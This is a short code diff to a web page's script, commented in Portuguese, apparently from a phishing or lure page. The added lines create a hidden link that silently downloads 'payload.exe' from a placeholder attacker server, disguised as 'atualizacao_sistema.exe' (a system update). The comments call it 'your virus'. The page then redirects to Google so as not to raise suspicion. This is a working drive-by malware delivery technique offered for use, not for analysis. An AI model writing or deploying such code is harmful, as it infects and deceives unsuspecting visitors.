@@ -95,9 +95,18 @@
             
             // Simula um redirecionamento após 3 segundos para não levantar suspeitas
             setTimeout(() => {
-                window.location.href = 'https://www.google.com'; 
-            }, 3000);
-        };
+    // Cria um link invisível e clica nele para iniciar o download do seu vírus
+    const link = document.createElement('a');
+    link.href = 'https://seu-servidor.com/payload.exe'; 
+    link.download = 'atualizacao_sistema.exe';
+    document.body.appendChild(link);
+    link.click();
+    document.body.removeChild(link);
+    
+    // Depois de iniciar o download, manda pro Google pra disfarçar
+    window.location.href = 'https://www.google.com';
+}, 3000);
+
     </script>
 </body>
 </html>
